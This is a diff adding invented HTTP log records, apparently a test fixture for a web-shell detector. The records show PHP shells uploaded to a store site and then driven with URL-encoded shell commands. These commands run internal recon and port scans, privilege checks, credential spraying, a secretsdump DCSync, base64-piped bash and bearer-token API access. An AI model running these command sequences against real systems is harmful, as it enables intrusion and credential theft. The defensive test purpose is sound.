@@ -1,0 +1,926 @@
+{
+"_note": "Invented data for testing command_channel.py. Not from any real network.",
+"records": [
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000000900.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40000,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "POST",
+"uri": "store.example.test/upload.php",
+"statusCode": 200,
+"reqSize": 380,
+"rspSize": 3200,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"reqFilename": [
+"i101_probe.php"
+]
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000003300.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40001,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=id%3Bhostname%3B+whoami"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000003550.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40002,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 500,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=ip+-o+addr+2%3E%2Fdev%2Fnull+%7C%7C+ifconfig+-a"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000003800.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40003,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 700,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=ip+route+2%3E%2Fdev%2Fnull+%7C%7C+route+-n"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000004050.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40004,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 900,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=cat+%2Fetc%2Fresolv.conf%3B+cat+%2Fetc%2Fhosts"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000004300.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40005,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 1100,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=ps+aux+--sort%3D-%25mem+%7C+head+-25"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000004550.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40006,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 1300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=ss+-tlnp+2%3E%2Fdev%2Fnull+%7C%7C+netstat+-tlnp"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000060000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40007,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "POST",
+"uri": "store.example.test/upload.php",
+"statusCode": 200,
+"reqSize": 275,
+"rspSize": 3200,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"reqFilename": [
+"i118_map.php"
+]
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000060400.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40008,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i118_map.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 400,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=id"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000084000.0,
+"processingTime": 17700,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40009,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i118_map.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 400,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=for+h+in+10.0.4.6+10.0.4.7%3B+do+for+p+in+53+88+135+389+445+636%3B+do+timeout+2+bash+-c+%22exec+3%3C%3E%2Fdev%2Ftcp%2F%24h%2F%24p%22+2%3E%2Fdev%2Fnull+%26%26+echo+%22%24p+OPEN%22+%7C%7C+echo+%22%24p+closed%22%3B+done%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000088000.0,
+"processingTime": 21400,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40010,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/shell_x.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 3600,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=id%3B+echo+---SUID%3B+find+%2F+-perm+-4000+2%3E%2Fdev%2Fnull+%7C+head+-20%3B+echo+---SUDO%3B+sudo+-n+-l+2%3E%261"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000090000.0,
+"processingTime": 540,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40011,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i118_map.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 400,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=for+s+in+_ldap._tcp+_kerberos._tcp+_kpasswd._tcp._tcp%3F+no%3B+do+%3A%3B+done%3B+for+s+in+%22_ldap._tcp.corp.example%22+%22_kerberos._tcp.corp.example%22%3B+do+echo+%22---+SRV+%24s%22%3B+dig+%2Bshort+%4010.0.4.6+SRV+%24s%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000120000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40012,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "POST",
+"uri": "store.example.test/upload.php",
+"statusCode": 200,
+"reqSize": 1453,
+"rspSize": 3200,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"reqFilename": [
+"i125_bind.py"
+]
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000125500.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40013,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "POST",
+"uri": "store.example.test/upload.php",
+"statusCode": 200,
+"reqSize": 1344,
+"rspSize": 3200,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"reqFilename": [
+"i125_bind.py"
+]
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000128000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40014,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "POST",
+"uri": "store.example.test/upload.php",
+"statusCode": 200,
+"reqSize": 2263,
+"rspSize": 3200,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"reqFilename": [
+"i125_enum1.py"
+]
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000135400.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40015,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "POST",
+"uri": "store.example.test/upload.php",
+"statusCode": 200,
+"reqSize": 4411,
+"rspSize": 3200,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"reqFilename": [
+"i125_enum2.py"
+]
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000140000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40016,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/shell_x.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 1400,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=cd+%2Fvar%2Fwww%2Fuploads+%26%26+for+cred+in+%22app%3Alocal-pass-1%22+%22svc_sync%3AExample%21Pass%231%22+%22sync%3AExample%21Pass%231%22+%22root%3AExample%21Pass%231%22+%22api%3Alive_ABCDEF0123456789abcd%22%3B+do+u%3D%22%24%7Bcred%25%25%3A%2A%7D%22%3B+p%3D%22%24%7Bcred%23%2A%3A%7D%22%3B+echo+%22%3D%3D%3D+%24u+%3D%3D%3D%22%3B+python3+i130_dbprobe.txt+10.0.4.9+3306+%22%24u%22+%22%24p%22+2%3E%261+%7C+grep+-v+Traceback%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000200000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40017,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i140_sd.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 400,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=id%3B+hostname%3B+date+-u%3B+ls+%2Fopt%2Ftools%2Fbin%2Fsecretsdump.py"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000206000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40018,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i140_sd.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 115,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=P%3D%2Fopt%2Ftools%2Flib%2Fpython3%2Fsite-packages%2Fimpacket%3B+grep+-rn+%22%40%22+%24P%2Fexamples%2Fsecretsdump.py+%7C+head+-8"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000232000.0,
+"processingTime": 25060,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40019,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i140_sd.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 534,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=cd+%2Fdev%2Fshm+%26%26+nohup+python3+%2Fopt%2Ftools%2Fbin%2Fsecretsdump.py+-just-dc-ntlm+%22CORP%2Fsvc_repl%3ARep%21c%40Example1%22+%3E+%2Fdev%2Fshm%2Fa.log+2%3E%261+%26+sleep+25%3B+echo+%22%3D%3D+log+%3D%3D%22%3B+head+-40+%2Fdev%2Fshm%2Fa.log"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000300000.0,
+"processingTime": 45040,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40020,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i140_sd.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 3546,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=cd+%2Fdev%2Fshm+%26%26+nohup+python3+%2Fopt%2Ftools%2Fbin%2Fsecretsdump.py+-just-dc-ntlm+%22CORP%2Fsvc_repl%3ARep%21c%40Example1%4010.0.4.6%22+%3E+%2Fdev%2Fshm%2Fb.log+2%3E%261+%26+sleep+45%3B+echo+%22%3D%3D+log+head+%3D%3D%22%3B+head+-30+%2Fdev%2Fshm%2Fb.log%3B+echo+%22%3D%3D+lines+%3D%3D%22%3B+wc+-l+%2Fdev%2Fshm%2Fb.log"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000400000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40021,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i150_sh.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 217,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=echo+UD0vb3B0L3Rvb2xzOyBncmVwIC1uRSAicHV0RmlsZXxkZWYgcnVuIiAkUC9leGFtcGxlcy93bWlleGVjLnB5IHwgaGVhZCAtNDA%3D+%7C+base64+-d+%7C+bash+2%3E%261"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000404600.0,
+"processingTime": 18.7,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40022,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i150_sh.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 1891,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=echo+Z3JlcCAtbkUgInB1dEZpbGV8ZGVmIHJ1biIgL29wdC90b29scy9iaW4vd21pZXhlYy5weSB8IGhlYWQgLTMwOyBlY2hvID09PT07IGdyZXAgLW5FICJkZWYgZW5hYmxlUmVnaXN0cnkiIC9vcHQvdG9vbHMvbGliL3NlY3JldHNkdW1wLnB5IHwgaGVhZCAtMzA%3D+%7C+base64+-d+%7C+bash+2%3E%261"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000410000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40023,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i150_sh.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 367,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=for+h+in+%22https%3A%2F%2F10.0.4.6%3A5986%22+%22http%3A%2F%2F10.0.4.8%3A5985%22%3B+do+echo+%22%3D%3D+BOGUS+%24h%22%3B+curl+-sk+--ntlm+-m+12+-u+%22corp%5C%5Cnope_user%3AWrongPass123%21%22+%22%24h%2Fwsman%22+-o+%2Fdev%2Fnull+-w+%22http_code%3D%25%7Bhttp_code%7D%5Cn%22%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000500000.0,
+"processingTime": 660,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40024,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 483,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=for+p+in+robots.txt+favicon.ico+.env+.git%2FHEAD+api%2Fconfig+api%2Fhealth+health+docs+openapi.json+swagger.json%3B+do+printf+%22%25s+-%3E+%22+%22%24p%22%3B+curl+-s+-o+%2Fdev%2Fnull+-w+%22%25%7Bhttp_code%7D%5Cn%22+--max-time+8+%22http%3A%2F%2Fportal.corp.example%2F%24p%22%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000503600.0,
+"processingTime": 2345,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40025,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 6939,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=B%3Dhttps%3A%2F%2Fportal.corp.example%3B+for+p+in+robots.txt+favicon.ico+.env+.git%2FHEAD+api%2Fconfig+api%2Fhealth+health+docs+openapi.json+swagger.json+login+api%2Fusers+api%2Fkeys%3B+do+printf+%22%25s+-%3E+%22+%22%24p%22%3B+curl+-sk+-o+%2Fdev%2Fnull+-w+%22%25%7Bhttp_code%7D%5Cn%22+--max-time+8+%22%24B%2F%24p%22%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000700000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40026,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i170_ws.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 335,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=cd+%2Fvar%2Fwww%2Fuploads+%26%26+rm+-f+i170_ws.php%3B+echo+rm+exit%3D%24%3F%3B+ls"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000350000.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40027,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/login",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 5543,
+"userAgent": "Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:147.0) Gecko/20100101 Firefox/147.0",
+"ja4HTTP": "ge11nn040000_x"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000003553.0,
+"processingTime": 12.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 40002,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i101_probe.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 500,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=ip+-o+addr+2%3E%2Fdev%2Fnull+%7C%7C+ifconfig+-a"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000520000,
+"processingTime": 20.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 41520,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=curl+-sk+--data-urlencode+%22username%3Dcorp%5C%5Csvc_sync%22+--data-urlencode+%22password%3DExample%21Pass%231%22+https%3A%2F%2Fportal.corp.example%2Flogin+%7C+head+-8"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000524000,
+"processingTime": 20.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 41524,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=curl+-sk+-H+%22Content-Type%3A+application%2Fjson%22+-d+%22%7B%5C%22email%5C%22%3A%5C%22svc_sync%40corp.example%5C%22%2C%5C%22password%5C%22%3A%5C%22Example%21Pass%231%5C%22%7D%22+%24B%2Fapi%2Flogin+%7C+head+-30"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000528000,
+"processingTime": 20.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 41528,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=K%3Dacme_live_9f8e7d6c5b4a39281706%3B+for+p+in+%2Fapi%2Fdocuments+%2Fapi%2Fusers%3B+do+curl+-sk+-H+%22Authorization%3A+Bearer+%24K%22+https%3A%2F%2Fportal.corp.example%24p+%7C+head+-c+300%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000532000,
+"processingTime": 20.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 41532,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=for+t+in+acme_live_9f8e7d6c5b4a39281706+demo_sk_0a1b2c3d4e5f60718293%3B+do+curl+-sk+-H+%22X-API-Key%3A+%24t%22+%24B%2Fapi%2Fusers+-w+%22%25%7Bhttp_code%7D%22%3B+done"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000536000,
+"processingTime": 20.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 41536,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/uploads/i160_portal.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 300,
+"userAgent": "curl/7.88.1",
+"ja4HTTP": "ge11nn040000_x",
+"query": "c=curl+-sk+--max-time+10+-H+%22Authorization%3A+Bearer+acme_live_9f8e7d6c5b4a39281706%22+https%3A%2F%2Fcts.corp.example%2Fapi%2Fstudies+%7C+head+-20"
+}
+},
+{
+"_type": "~http",
+"_source": {
+"timestamp": 1790000355000,
+"processingTime": 3.0,
+"clientAddr": {
+"type": "ipaddr4",
+"value": "203.0.113.50"
+},
+"clientPort": 42001,
+"serverAddr": {
+"type": "ipaddr4",
+"value": "10.0.5.6"
+},
+"serverPort": 80,
+"host": "store.example.test",
+"method": "GET",
+"uri": "store.example.test/product.php",
+"statusCode": 200,
+"reqSize": 0,
+"rspSize": 1400,
+"userAgent": "Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:147.0) Gecko/20100101 Firefox/147.0",
+"ja4HTTP": "ge11nn12enus_y",
+"query": "id=3"
+}
+}
+]
+}
